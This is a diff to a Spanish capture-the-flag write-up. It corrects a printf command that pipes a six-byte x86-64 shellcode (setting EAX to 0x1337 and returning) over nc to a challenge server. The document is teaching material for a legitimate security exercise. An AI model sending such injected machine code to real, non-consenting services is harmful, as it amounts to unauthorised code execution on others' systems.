@@ -37,7 +37,7 @@ En la arquitectura x86-64, escribir en `EAX` establece el valor de retorno enter
 Comando reproducible desde Termux:
 
 ```bash
-printf '\\xb8\\x37\\x13\\x00\\x00\\xc3' | nc -w 3 chals.tropicalhunters.com 9008
+printf '\xb8\x37\x13\x00\x00\xc3' | nc -w 3 chals.tropicalhunters.com 9008
 ```
 
 ## Evidencia y resultado
